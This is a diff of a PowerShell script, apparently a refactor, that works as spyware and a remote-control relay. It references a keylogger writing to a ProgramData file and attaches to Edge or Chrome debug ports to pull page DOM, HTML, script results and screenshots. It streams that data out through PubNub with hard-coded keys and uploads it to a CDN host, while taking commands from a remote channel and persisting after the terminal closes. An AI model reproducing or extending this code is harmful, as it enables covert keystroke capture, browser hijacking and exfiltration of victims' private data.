@@ -3,8 +3,11 @@
 # Wait-Debugger
 
 Add-Type -AssemblyName System.Web
+Add-Type -AssemblyName System.Windows.Forms
+Add-Type -AssemblyName System.Drawing
 
 $script:scriptfname = [System.IO.Path]::GetFileName($PSCommandPath)
+$script:relayname = "pscdp.relay.ps1"
 
 $scriptGuid = '70d8ab8e-fdb2-4076-9fd8-ba81c1be92e3' # Use a unique GUID for each script
 # $createdNew = $false
@@ -15,10 +18,7 @@ $scriptGuid = '70d8ab8e-fdb2-4076-9fd8-ba81c1be92e3' # Use a unique GUID for eac
     #exit 1
 #}
 
-Add-Type -AssemblyName System.Windows.Forms
-Add-Type -AssemblyName System.Drawing
-
-# note: keeps running even after terminal closed down
+# BUG keeps running even after terminal closed down
 Add-Type -TypeDefinition '
 using System;
 using System.Diagnostics;
@@ -95,7 +95,7 @@ public class KeyLogger
 ' -ReferencedAssemblies System.Windows.Forms
 
 function Get-Identity {
-    $ScriptName = "pscdp.relay.ps1"
+    $ScriptName = $script:scriptfname
 
     $ComputerName = $env:COMPUTERNAME
     
@@ -103,8 +103,6 @@ function Get-Identity {
     
     return "$ScriptName|$ComputerName|$UserName|PowerShell-$PSVersionTable"
 }
-
-$script:identitykvpstr = Get-Identity | ConvertTo-Json
 
 $script:logger_logmsg_i = 0
 function Log-Msg {
@@ -159,14 +157,337 @@ function Take-Screenshot() {
     return $base64String
 }
 
-function Get-FrontendUrls() {
-}
-
 function Get-KeyboardLog() {
     $text = Get-Content -Path "C:\ProgramData\owd\owdkeyboardlog.txt" -Raw
 
     return $text
 }
+
+<# --- #>
+
+$script:pingpbtarget_callback = {
+    param(
+        [PSCDPResult]$Response, [PSCDP]$cdpobj
+    )
+   
+    $cdpobj.pbpingresponses.Add( $Response )
+
+    if ( $Response.iserror ) {
+        $cdpobj.pbpingerrors.Add( $Response )
+        return
+    } 
+
+    $cdpobj.pbpingcheck = 0
+}
+
+$script:browserversion_callback = {
+    param(
+        [object]$Response, [PSCDP]$cdpobj
+    )
+
+    $cdpobj.browserversion = $Response.result
+}
+
+$script:runtime_enable_callback = {
+    param(
+        [PSCDPResult]$Response, [PSCDP]$cdpobj
+    )
+
+    if ( $Response.iserror ) {
+        return
+    }
+
+    $cmd = $Response.cmd
+
+    $target = $cmd.target
+
+    $target = $cdpobj.GetTarget($target.targetId)
+
+    if ( $null -eq $target ) {
+        return
+    }
+
+    if ( $cmd.method -eq 'Page.enable' ) {
+        $target.page_enable_ok = $true
+    } elseif ( $cmd.method -eq 'Page.setLifecycleEventsEnabled' ) {
+        $target.page_setLifecycleEventsEnabled_ok = $true
+    } elseif ( $cmd.method -eq 'DOM.enable' ) {
+        $target.dom_enable_ok = $true
+    } elseif ( $cmd.method -eq 'Runtime.enable' ) {
+        $target.runtime_enable_ok = $true
+    }
+}
+
+$script:emulation_enable_callback = {
+    param(
+        [PSCDPResult]$Response, [PSCDP]$cdpobj
+    )
+
+    $target = $Response.cmd.target
+
+    $target.emulation_enable_ok = $true
+}
+
+# TODO: upload to bunny and send back download link
+$script:captureScreenshot_callback = {
+    param(
+        [object]$Response, [PSCDP]$cdpobj
+    )
+
+    $cmd = $Response.cmd.builtincmd
+    $target = $Response.cmd.target
+    $target = $cdpobj.GetTarget($target.targetId)
+
+    $resultout = @{
+        builtincmd=$cmd.builtincmd
+        source=$script:relayname
+        destination=$cmd.source
+        cmdid=$cmd.cmdid
+        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
+        ts=$(Get-Timestamp)
+        result=$null
+        targetId=$cmd.targetid
+    }
+
+    try {
+        $imagedata=$Response.result.data
+
+        $chunkSize = 512
+        $imagelength = $imagedata.length
+        $chunkcount = [int] ( $imagelength / $chunkSize )
+        $remainderlength = $imagelength % $chunkSize
+
+        $chunks = [System.Collections.Generic.List[string]]::new()
+
+        $tchunkcount = $chunkcount
+
+        if ( $remainderlength -gt 0 ) {
+            $tchunkcount = $chunkcount - 1
+        }
+
+        for ($i = 0; $i -lt $tchunkcount; $i++ ) {
+            $substr = ""
+            try {
+                $substr = $imagedata.Substring( $i*$chunkSize, $chunkSize )
+            } catch {
+                Log-Msg $_
+            }
+
+            $chunks.Add( $substr )
+        }
+
+        if ( $remainderlength -gt 0 ) {
+            $chunks.Add( $imagedata.Substring( ($chunkcount-1)*$chunkSize ) )
+        }
+
+        if ( $null -eq $chunks -or $chunks.length -le 0 ) {
+            Log-Msg "pass"
+        }
+
+        for ($i = 0; $i -lt $chunks.Count; $i++ ) {
+
+            $result = @{ imagedata="" }
+            $result['imagedata'] = $chunks[$i]
+
+            $resultout['result'] = $result
+
+            $resultout['ts']=$(Get-Timestamp)
+
+            $resultout['chunkcount'] = $chunkcount
+            $resultout['chunksize'] = $chunksize
+            $resultout['chunkindex'] = $i
+            $resultout['remainderlength'] = $remainderlength
+            
+            $script:pb.SendMessage($resultout)
+        }
+    } catch {
+        Log-Msg $_
+    }
+
+}
+
+$script:attachToTarget_callback = {
+    param(
+        [object]$Response, [PSCDP]$cdpobj
+    )
+
+    $cmd =  $Response.cmd
+    $target = $cmd.target
+
+    if ( ! $Response.iserror ) {
+        $sessionId = $Response.result.sessionId
+
+        if ( [string]::IsNullOrWhiteSpace($sessionId) ) {
+            return
+        }
+
+        if ( $target.sessionId -ne $sessionId ) {
+            $target.sessionId = $sessionId
+        }
+    }
+    
+}
+
+$script:getTargets_callback = {
+    param(
+        [object]$Response, [PSCDP]$cdpobj
+    )
+
+    $cmd = $Response.cmd.builtincmd
+
+    $resultout = @{
+        builtincmd=$cmd.builtincmd
+        source=$script:relayname
+        destination=$cmd.source
+        cmdid=$cmd.cmdid
+        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
+        ts=$(Get-Timestamp)
+        result=$null
+        targetId=$Response.cmd.target.targetId
+    }
+
+    $ttargets = $Response.result.targetInfos
+
+    $cdpobj.UpdateTargets($ttargets)
+
+    $targets = $cdpobj.targets
+
+    $ttargets = $targets | ForEach-Object { $_.GetDict() }
+
+    $resultout['result'] = $ttargets
+
+    $script:pb.SendMessage($resultout)
+}
+
+$script:evaluate_callback = {
+    param(
+        [PSCDPResult]$Response, [PSCDP]$cdpobj
+    )
+
+    $cmd = $Response.cmd.builtincmd
+
+    $resultout = @{
+        builtincmd=$cmd.builtincmd
+        source=$script:relayname
+        destination=$cmd.source
+        cmdid=$cmd.cmdid
+        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
+        ts=$(Get-Timestamp)
+        result=$null
+        targetId=$Response.cmd.target.targetId
+    }
+
+    $resltstr = $Response.GetResultStr()
+    
+    if ( $null -eq $resltstr ) {
+        $resltstr=""
+    }
+
+    $bytes = [System.Text.Encoding]::UTF8.GetBytes($resltstr)
+    $base64str = [Convert]::ToBase64String($bytes)
+
+    $resultout['result'] = $base64str
+
+    $script:pubnubws.SendPBMessage($resultout)
+}
+
+$script:GetTargetHTML_callback = {
+    param(
+        [object]$Response, [PSCDP]$cdpobj
+    )
+
+    $cmd = $Response.cmd.builtincmd
+
+    $resultout = @{
+        builtincmd=$cmd.builtincmd
+        source=$script:relayname
+        destination=$cmd.source
+        cmdid=$cmd.cmdid
+        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
+        ts=$(Get-Timestamp)
+        result=$null
+        targetId=$target.targetId
+    }
+
+    $resltstr = $Response.result.result.value
+    
+    if ( [string]::IsNullOrEmpty($resltstr) ) {
+        $resltstr=""
+    }
+
+    $bytes = [System.Text.Encoding]::UTF8.GetBytes($resltstr)
+    # $base64str = [Convert]::ToBase64String($bytes)
+    
+    $fid = [string]( Get-Random -Minimum 10000000 -Maximum 100000000 )
+    $fname = "GetTargetHTML_" + $fid + ".txt"
+    $response = Upload-Bunny $bytes $fname
+
+    $response = $response | ConvertFrom-Json -AsHashtable
+
+    # TODO check if response status is ok, etc.
+
+    $resultout['result'] = ${ 
+        url="https://testdev2829pull.b-cdn.net/$fname"
+        response=$response
+    }
+
+    $script:pubnubws.SendPBMessage($resultout)
+}
+
+$script:getdom_callback = {
+    param(
+        [PSCDPResult]$Response, [PSCDP]$cdpobj
+    )
+
+    if ( $Response.iserror ) {
+        return
+    } 
+
+    $obj = $Response.result.root
+
+    $result = ProcessDOMObj($obj)
+
+    if ( $null -eq $result ) {
+        $result = @{} # TODO insert error flag
+    }
+
+    $cmd = $Response.cmd.builtincmd
+
+    $resultout = @{
+        builtincmd=$cmd.builtincmd
+        source=$script:relayname
+        destination=$cmd.source
+        cmdid=$cmd.cmdid
+        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
+        ts=$(Get-Timestamp)
+        result=$null
+        targetId=$cmd.targetId
+        isbase64=$true
+    }
+
+    $jsonstr = $result | ConvertTo-Json -Depth 10 # TODO might not be adequate -- 
+
+    $bytes = [System.Text.Encoding]::UTF8.GetBytes($jsonstr)
+    $base64str = [Convert]::ToBase64String($bytes)
+
+    $chunkSize = 4096 # max pubnub allows is 32 KiB
+    if ( $base64str.length -ge $chunkSize ) {
+        $messages = GetChunks $resultout $base64str $chunkSize
+    } else {
+        $resultout['result'] = $base64str
+        $resultout['ischunked'] = $false
+        $script:pb.SendMessage($resultout)
+
+        return
+    }
+
+    $messages | ForEach-Object {
+        $script:pb.SendMessage($_)
+    }
+
+}
+
+<# --- #>
 
 class PSCDPCommandException : System.Exception {
     PSCDPCommandException([string]$message) : base($message) {}
@@ -543,401 +864,7 @@ class PSCDPTarget {
     }
 }
 
-$script:pingpbtarget_callback = {
-    param(
-        [PSCDPResult]$Response, [PSCDP]$cdpobj
-    )
-   
-    $cdpobj.pbpingresponses.Add( $Response )
-
-    if ( $Response.iserror ) {
-        $cdpobj.pbpingerrors.Add( $Response )
-        return
-    } 
-
-    $cdpobj.pbpingcheck = 0
-}
-
-$script:browserversion_callback = {
-    param(
-        [object]$Response, [PSCDP]$cdpobj
-    )
-
-    $cdpobj.browserversion = $Response.result
-}
-
-$script:runtime_enable_callback = {
-    param(
-        [PSCDPResult]$Response, [PSCDP]$cdpobj
-    )
-
-    if ( $Response.iserror ) {
-        return
-    }
-
-    $cmd = $Response.cmd
-
-    $target = $cmd.target
-
-    $target = $cdpobj.GetTarget($target.targetId)
-
-    if ( $null -eq $target ) {
-        return
-    }
-
-    if ( $cmd.method -eq 'Page.enable' ) {
-        $target.page_enable_ok = $true
-    } elseif ( $cmd.method -eq 'Page.setLifecycleEventsEnabled' ) {
-        $target.page_setLifecycleEventsEnabled_ok = $true
-    } elseif ( $cmd.method -eq 'DOM.enable' ) {
-        $target.dom_enable_ok = $true
-    } elseif ( $cmd.method -eq 'Runtime.enable' ) {
-        $target.runtime_enable_ok = $true
-    }
-}
-
-$script:emulation_enable_callback = {
-    param(
-        [PSCDPResult]$Response, [PSCDP]$cdpobj
-    )
-
-    $target = $Response.cmd.target
-
-    $target.emulation_enable_ok = $true
-}
-
-# TODO: upload to bunny and send back download link
-$script:captureScreenshot_callback = {
-    param(
-        [object]$Response, [PSCDP]$cdpobj
-    )
-
-    $cmd = $Response.cmd.builtincmd
-    $target = $Response.cmd.target
-    $target = $cdpobj.GetTarget($target.targetId)
-
-    $resultout = @{
-        builtincmd=$cmd.builtincmd
-        source="pscdp.relay.ps1"
-        destination=$cmd.source
-        cmdid=$cmd.cmdid
-        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
-        ts=$(Get-Timestamp)
-        result=$null
-        targetId=$cmd.targetid
-    }
-
-    try {
-        $imagedata=$Response.result.data
-
-        $chunkSize = 512
-        $imagelength = $imagedata.length
-        $chunkcount = [int] ( $imagelength / $chunkSize )
-        $remainderlength = $imagelength % $chunkSize
-
-        $chunks = [System.Collections.Generic.List[string]]::new()
-
-        $tchunkcount = $chunkcount
-
-        if ( $remainderlength -gt 0 ) {
-            $tchunkcount = $chunkcount - 1
-        }
-
-        for ($i = 0; $i -lt $tchunkcount; $i++ ) {
-            $substr = ""
-            try {
-                $substr = $imagedata.Substring( $i*$chunkSize, $chunkSize )
-            } catch {
-                Log-Msg $_
-            }
-
-            $chunks.Add( $substr )
-        }
-
-        if ( $remainderlength -gt 0 ) {
-            $chunks.Add( $imagedata.Substring( ($chunkcount-1)*$chunkSize ) )
-        }
-
-        if ( $null -eq $chunks -or $chunks.length -le 0 ) {
-            Log-Msg "pass"
-        }
-
-        for ($i = 0; $i -lt $chunks.Count; $i++ ) {
-
-            $result = @{ imagedata="" }
-            $result['imagedata'] = $chunks[$i]
-
-            $resultout['result'] = $result
-
-            $resultout['ts']=$(Get-Timestamp)
-
-            $resultout['chunkcount'] = $chunkcount
-            $resultout['chunksize'] = $chunksize
-            $resultout['chunkindex'] = $i
-            $resultout['remainderlength'] = $remainderlength
-            
-            $script:pb.SendMessage($resultout)
-        }
-    } catch {
-        Log-Msg $_
-    }
-
-}
-
-$script:attachToTarget_callback = {
-    param(
-        [object]$Response, [PSCDP]$cdpobj
-    )
-
-    $cmd =  $Response.cmd
-    $target = $cmd.target
-
-    if ( ! $Response.iserror ) {
-        $sessionId = $Response.result.sessionId
-
-        if ( [string]::IsNullOrWhiteSpace($sessionId) ) {
-            return
-        }
-
-        if ( $target.sessionId -ne $sessionId ) {
-            $target.sessionId = $sessionId
-        }
-    }
-    
-}
-
-$script:getTargets_callback = {
-    param(
-        [object]$Response, [PSCDP]$cdpobj
-    )
-
-    $cmd = $Response.cmd.builtincmd
-
-    $resultout = @{
-        builtincmd=$cmd.builtincmd
-        source="pscdp.relay.ps1"
-        destination=$cmd.source
-        cmdid=$cmd.cmdid
-        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
-        ts=$(Get-Timestamp)
-        result=$null
-        targetId=$Response.cmd.target.targetId
-    }
-
-    $ttargets = $Response.result.targetInfos
-
-    $cdpobj.UpdateTargets($ttargets)
-
-    $targets = $cdpobj.targets
-
-    $ttargets = $targets | ForEach-Object { $_.GetDict() }
-
-    $resultout['result'] = $ttargets
-
-    $script:pb.SendMessage($resultout)
-}
-
-$script:evaluate_callback = {
-    param(
-        [PSCDPResult]$Response, [PSCDP]$cdpobj
-    )
-
-    $cmd = $Response.cmd.builtincmd
-
-    $resultout = @{
-        builtincmd=$cmd.builtincmd
-        source="pscdp.relay.ps1"
-        destination=$cmd.source
-        cmdid=$cmd.cmdid
-        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
-        ts=$(Get-Timestamp)
-        result=$null
-        targetId=$Response.cmd.target.targetId
-    }
-
-    $resltstr = $Response.GetResultStr()
-    
-    if ( $null -eq $resltstr ) {
-        $resltstr=""
-    }
-
-    $bytes = [System.Text.Encoding]::UTF8.GetBytes($resltstr)
-    $base64str = [Convert]::ToBase64String($bytes)
-
-    $resultout['result'] = $base64str
-
-    $script:pubnubws.SendPBMessage($resultout)
-}
-
-$script:GetTargetHTML_callback = {
-    param(
-        [object]$Response, [PSCDP]$cdpobj
-    )
-
-    $cmd = $Response.cmd.builtincmd
-
-    $resultout = @{
-        builtincmd=$cmd.builtincmd
-        source="pscdp.relay.ps1"
-        destination=$cmd.source
-        cmdid=$cmd.cmdid
-        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
-        ts=$(Get-Timestamp)
-        result=$null
-        targetId=$target.targetId
-    }
-
-    $resltstr = $Response.result.result.value
-    
-    if ( [string]::IsNullOrEmpty($resltstr) ) {
-        $resltstr=""
-    }
-
-    $bytes = [System.Text.Encoding]::UTF8.GetBytes($resltstr)
-    # $base64str = [Convert]::ToBase64String($bytes)
-    
-    $fid = [string]( Get-Random -Minimum 10000000 -Maximum 100000000 )
-    $fname = "GetTargetHTML_" + $fid + ".txt"
-    $response = Upload-Bunny $bytes $fname
-
-    $response = $response | ConvertFrom-Json -AsHashtable
-
-    # TODO check if response status is ok, etc.
-
-    $resultout['result'] = ${ 
-        url="https://testdev2829pull.b-cdn.net/$fname"
-        response=$response
-    }
-
-    $script:pubnubws.SendPBMessage($resultout)
-}
-
-$script:getdom_callback = {
-    param(
-        [PSCDPResult]$Response, [PSCDP]$cdpobj
-    )
-
-    if ( $Response.iserror ) {
-        return
-    } 
-
-    $obj = $Response.result.root
-
-    $result = ProcessDOMObj($obj)
-
-    if ( $null -eq $result ) {
-        $result = @{} # TODO insert error flag
-    }
-
-    $cmd = $Response.cmd.builtincmd
-
-    $resultout = @{
-        builtincmd=$cmd.builtincmd
-        source="pscdp.relay.ps1"
-        destination=$cmd.source
-        cmdid=$cmd.cmdid
-        resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
-        ts=$(Get-Timestamp)
-        result=$null
-        targetId=$cmd.targetId
-        isbase64=$true
-    }
-
-    $jsonstr = $result | ConvertTo-Json -Depth 10 # TODO might not be adequate -- 
-
-    $bytes = [System.Text.Encoding]::UTF8.GetBytes($jsonstr)
-    $base64str = [Convert]::ToBase64String($bytes)
-
-    $chunkSize = 4096 # max pubnub allows is 32 KiB
-    if ( $base64str.length -ge $chunkSize ) {
-        $messages = GetChunks $resultout $base64str $chunkSize
-    } else {
-        $resultout['result'] = $base64str
-        $resultout['ischunked'] = $false
-        $script:pb.SendMessage($resultout)
-
-        return
-    }
-
-    $messages | ForEach-Object {
-        $script:pb.SendMessage($_)
-    }
-
-}
-
-function GetChunks {
-    param([hashtable]$tresultout, [string]$imagedata, [int32]$chunkSize = 512)
-
-    if ( $null -eq $tresultout ) {
-        return $null
-    }
-
-    if ( [string]::IsNullOrEmpty($imagedata) ) {
-        return $null
-    }
-
-    $imagelength = $imagedata.length
-
-    $messages = [System.Collections.Generic.List[hashtable]]::new()
-
-    if ( $imagelength -le $chunkSize ) {
-        $resultout = $tresultout.Clone()
-        
-        $resultout['ts']=$(Get-Timestamp)
-        $resultout['ischunked'] = $true
-        $resultout['result'] = @{ imagedata=$imagedata }
-        $resultout['chunkcount'] = $chunkcount
-        $resultout['chunksize'] = $chunksize
-        $resultout['chunkindex'] = $i
-        $resultout['remainderlength'] = $remainderlength
-
-        $messages.Add($resultout)
-
-        return $messages
-    }   
-
-    $chunks = [System.Collections.Generic.List[string]]::new()
-
-    $chunkcount = [int] ( $imagelength / $chunkSize )
-    $remainderlength = $imagelength % $chunkSize
-
-    $tchunkcount = $chunkcount
-
-    if ( $remainderlength -gt 0 ) {
-        $tchunkcount = $chunkcount - 1
-    }
-
-    for ($i = 0; $i -lt $tchunkcount; $i++ ) {
-        $substr = ""
-        $substr = $imagedata.Substring( $i*$chunkSize, $chunkSize )
-        $chunks.Add( $substr )
-    }
-
-    if ( $remainderlength -gt 0 ) {
-        $chunks.Add( $imagedata.Substring( ($chunkcount-1)*$chunkSize ) )
-    }
-
-    if ( $chunks.Count -ne $chunkcount ) {
-        Log-Msg "pass"
-    }
-
-    for ($i = 0; $i -lt $chunks.Count; $i++ ) {
-
-        $resultout = $tresultout.Clone()
-
-        $resultout['ts'] = $( Get-Timestamp )
-        $resultout['result'] = @{ imagedata=$chunks[$i] }
-        $resultout['ischunked'] = $true
-        $resultout['chunkcount'] = $chunkcount
-        $resultout['chunksize'] = $chunksize
-        $resultout['chunkindex'] = $i
-        $resultout['remainderlength'] = $remainderlength
-        
-        $messages.Add($resultout)
-    }
-
-    return $messages
-}
+<# --- #>
 
 function ProcessDOMObj {
     param([PSCustomObject]$obj)
@@ -1048,89 +975,6 @@ function Exec-CDP {
     Log-Msg "pass"
 }
 
-function ChunkBytes {
-    [OutputType([hashtable])]
-    param([string]$imagedata, [int32]$chunkSize = 512)
-
-    $chunks = [System.Collections.Generic.List[string]]::new()
-
-    $resultout = @{}
-
-    $resultout['chunksize'] = $chunkSize
-    $resultout['chunks'] = $chunks
-    $resultout['chunkcount'] = -1
-    $resultout['remainderlength'] = -1
-
-    if ( [string]::IsNullOrEmpty($imagedata) ) {
-        return $resultout
-    }
-
-    $imagelength = $imagedata.length
-    $chunkcount = [int] ( $imagelength / $chunkSize )
-    $remainderlength = $imagelength % $chunkSize
-
-    $tchunkcount = $chunkcount
-
-    if ( $remainderlength -gt 0 ) {
-        $tchunkcount = $chunkcount - 1
-    }
-
-    for ($i = 0; $i -lt $tchunkcount; $i++ ) {
-        $substr = ""
-        $substr = $imagedata.Substring( $i*$chunkSize, $chunkSize )
-
-        $chunks.Add( $substr )
-    }
-
-    if ( $remainderlength -gt 0 ) {
-        $chunks.Add( $imagedata.Substring( ($chunkcount-1)*$chunkSize ) )
-    }
-
-    $resultout['chunks'] = $chunks    
-    $resultout['remainderlength'] = $remainderlength
-    $resultout['chunkcount'] = $chunkcount
-
-    return $resultout
-}
-
-# http GET/POST requests to chrome cdp
-function Process-CDP {
-    param($cmd) # TODO implement PSBuiltInCmd class
-
-    $devurl = $cmd.url
-
-    if ( [string]::IsNullOrEmpty($devurl) ) {
-        return $null
-    }
-
-    $ret = @{}
-
-    $uri = [uri]$devurl
-    $params = [System.Web.HttpUtility]::ParseQueryString($uri.Query)
-
-    $httpres = Invoke-WebRequest -Method Get -Uri $devurl -ErrorAction Stop -UseBasicParsing
-
-    # TODO check $httpres.StatusCode
-    # handle errors gracefully
-    
-    $byteArray = $httpres.RawContentStream.ToArray()
-
-    if ( $params.AllKeys.Contains("testchunking") ) {
-        $byteArray = $byteArray + (, [byte]0 * 16384)
-    }
-
-    $bodystr = [System.Convert]::ToBase64String($byteArray)
-
-    $ret = @{
-        headers=$httpres.Headers
-        body=$bodystr
-        requesturl=$devurl
-        statuscode=$httpres.StatusCode
-    }
-
-    return $ret
-}
-
 function Process-CDPBridge {
     param([hashtable]$cmd, [PSCDP]$cdpbridge)
 
@@ -1148,6 +992,80 @@ function Process-CDPBridge {
     $targetId = $cmd['targetId']
 
     $cdpbridge.AddCmd($payload)
+}
+
+function GetChunks {
+    param([hashtable]$tresultout, [string]$imagedata, [int32]$chunkSize = 512)
+
+    if ( $null -eq $tresultout ) {
+        return $null
+    }
+
+    if ( [string]::IsNullOrEmpty($imagedata) ) {
+        return $null
+    }
+
+    $imagelength = $imagedata.length
+
+    $messages = [System.Collections.Generic.List[hashtable]]::new()
+
+    if ( $imagelength -le $chunkSize ) {
+        $resultout = $tresultout.Clone()
+        
+        $resultout['ts']=$(Get-Timestamp)
+        $resultout['ischunked'] = $true
+        $resultout['result'] = @{ imagedata=$imagedata }
+        $resultout['chunkcount'] = $chunkcount
+        $resultout['chunksize'] = $chunksize
+        $resultout['chunkindex'] = $i
+        $resultout['remainderlength'] = $remainderlength
+
+        $messages.Add($resultout)
+
+        return $messages
+    }   
+
+    $chunks = [System.Collections.Generic.List[string]]::new()
+
+    $chunkcount = [int] ( $imagelength / $chunkSize )
+    $remainderlength = $imagelength % $chunkSize
+
+    $tchunkcount = $chunkcount
+
+    if ( $remainderlength -gt 0 ) {
+        $tchunkcount = $chunkcount - 1
+    }
+
+    for ($i = 0; $i -lt $tchunkcount; $i++ ) {
+        $substr = ""
+        $substr = $imagedata.Substring( $i*$chunkSize, $chunkSize )
+        $chunks.Add( $substr )
+    }
+
+    if ( $remainderlength -gt 0 ) {
+        $chunks.Add( $imagedata.Substring( ($chunkcount-1)*$chunkSize ) )
+    }
+
+    if ( $chunks.Count -ne $chunkcount ) {
+        Log-Msg "pass"
+    }
+
+    for ($i = 0; $i -lt $chunks.Count; $i++ ) {
+
+        $resultout = $tresultout.Clone()
+
+        $resultout['ts'] = $( Get-Timestamp )
+        $resultout['result'] = @{ imagedata=$chunks[$i] }
+        $resultout['ischunked'] = $true
+        $resultout['chunkcount'] = $chunkcount
+        $resultout['chunksize'] = $chunksize
+        $resultout['chunkindex'] = $i
+        $resultout['remainderlength'] = $remainderlength
+        
+        $messages.Add($resultout)
+    }
+
+    return $messages
 }
 
 function Send-ResultStr {
@@ -1204,7 +1122,7 @@ function Process-BuiltInCommand {
 
     $resultout = @{
         builtincmd=$cmd.builtincmd
-        source="pscdp.relay.ps1"
+        source=$script:relayname
         destination=$cmd.source
         cmdid=$cmd.cmdid
         resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
@@ -1213,18 +1131,14 @@ function Process-BuiltInCommand {
         isbase64=$true
     }
 
-    if ( $cmd.builtincmd -eq "ProcessCDP" ) {
-        $result = Process-CDP($cmd)
-        $result
-
-    } elseif ( $cmd.builtincmd -eq "ConnectPageSocket" ) {
+    if ( $cmd.builtincmd -eq "ConnectPageSocket" ) {
         $targetId = $cmd['targetId']
 
         if ( [string]::IsNullOrWhiteSpace($targetId) ) {
             return # TODO return response indicating error
         } else {
 
-            $newws = [PSCDP]::new($script:chrome_debugport, $targetId, $targetId)
+            $newws = [PSCDP]::new($script:client_debugport, $targetId, $targetId)
             try {
                 $newws.ConnectCdpBridge()
             } catch {
@@ -1427,35 +1341,17 @@ function Process-PubNubEvent {
 
     param([hashtable]$Message,[PSCDP]$cdpobj)
 
-    # $payload = $Message | ConvertFrom-Json # should have cmdid, etc.
     $payload = $Message
 
-    if ( $payload.source -eq "pscdp.relay.ps1" ) {
+    if ( $payload.source -eq $script:relayname ) {
         return
-    } elseif ( ! ( $payload.destination -eq "pscdp.relay.ps1" ) ) {
+    } elseif ( ! ( $payload.destination -eq $script:relayname ) ) {
         return
     } elseif ( [string]::IsNullOrEmpty($payload.builtincmd) ) {
         return
     }
 
     Process-BuiltInCommand $payload $cdpobj
-}
-
-function Ping-DebugPort {
-    param($debugport)
-
-    try {
-        $targets = Invoke-RestMethod -Uri "http://localhost:$debugport/json" -UserBasicParsing -ErrorAction Stop
-        $targets = $targets.Content | ConvertFrom-Json
-    } catch [System.Net.WebException] {
-        Log-Msg $_
-        return $null
-    }        
-
-    # $targets | Select-Object title, id, webSocketDebuggerUrl
-    $targets = $targets | Where-Object { $_.type -eq "page" }
-
-    return $targets
 }
 
 function Publish-PBMessage {
@@ -1469,7 +1365,7 @@ function Publish-PBMessage {
 
     $pbmsg = @{
         builtincmd="ProcessCDPBridge"
-        source="pscdp.relay.ps1"
+        source=$script:relayname
         destination="nodecdpproxy.js"
         ts=$(Get-Timestamp)
         resultid=$(Get-Random -Minimum 10000000 -Maximum 99999999)
@@ -1487,8 +1383,8 @@ class PSCDPException : System.Exception {
     }
 }
 
+# TODO implement
 class PSBuiltInCmd {
-
 }
 
 class PSCDP {
@@ -2383,7 +2279,7 @@ class PubNub {
     $PublishKey = "pub-c-bd83b994-1964-4760-9bf2-142ceadf7f66"
     $SubscribeKey = "sub-c-62ba6c3d-b786-4be3-a033-e472ab227774"
     $Channel = "clientid_88992233_JS_client"
-    $UUID     = $scriptfname
+    $UUID     = $script:scriptfname
 
     $baseUrl  = "ps.pndsn.com"
     
@@ -2622,15 +2518,48 @@ class PubNub {
     }
 }
 
+function Ping-DebugPort {
+    param($debugport)
+
+    try {
+        $targets = Invoke-RestMethod -Uri "http://localhost:$debugport/json" -UserBasicParsing -ErrorAction Stop
+        $targets = $targets.Content | ConvertFrom-Json
+    } catch [System.Net.WebException] {
+        Log-Msg $_
+        return $null
+    }        
+
+    # $targets | Select-Object title, id, webSocketDebuggerUrl
+    $targets = $targets | Where-Object { $_.type -eq "page" }
+
+    return $targets
+}
+
 <# --- #>
 
 $script:msedge_debugport = 9222
 $script:chrome_debugport = 9223
+$script:client_debugport = $null
 
 $msedge_targets = Ping-DebugPort $script:msedge_debugport
-$chrome_targets = Ping-DebugPort $script:chrome_debugport
+
+if ( $null -ne $msedge_targets -and $msedge_targets.Count -ge  1 ) {
+    $script:client_debugport = $script:msedge_debugport
+} else {
+    $chrome_targets = Ping-DebugPort $script:chrome_debugport
+
+    if ( $null -ne $chrome_targets -and $chrome_targets.Count -ge  1 ) {
+        $script:client_debugport = $script:chrome_debugport
+    } else {
+        Write-Error 'no active debug ports found'
+        exit
+    }
+
+}
+
 
 <# --- #>
+$script:scriptidentity = Get-Identity
 
 $keyboardlogger = {
     try {
@@ -2646,7 +2575,7 @@ $keyboardlogger = {
 # $asyncResult = $ps.BeginInvoke()
 
 if ( [string]::IsNullOrWhiteSpace($script:scriptfname) ) {
-    $script:scriptfname = "pscdp.relay.ps1"
+    $script:scriptfname = $script:relayname
 }
 
 $script:pb = [PubNub]::new()
@@ -2659,7 +2588,7 @@ $script:pb.EventHandler = {
     Process-PubNubEvent -Message $pbmsg -cdpobj $script:clientws
 }
 
-$script:clientws = [PSCDP]::new($script:chrome_debugport, "clientws")
+$script:clientws = [PSCDP]::new($script:client_debugport, "clientws")
 $script:clientws.ConnectCdp()
 
 $script:wslist = [System.Collections.Generic.Dictionary[string, PSCDP]]::new()
@@ -2676,15 +2605,14 @@ $i = 0
 
 while ( $true ) {
 
-    Log-Msg "new iteration -- $i/$n"
-
+    # PubNub
     try {
         $pb.Iterate()
     } catch {
         Log-Msg $_
     }
 
-
+    # Client
     try {
         [PSCDP]::Iterate($script:clientit)
     } catch {
@@ -2694,6 +2622,7 @@ while ( $true ) {
         # TODO log report exceptions
     }
 
+    # CDP Bridge
     foreach ( $kvp in $script:wslist.GetEnumerator()) {
         try {
             $cdpobj = $kvp.Value
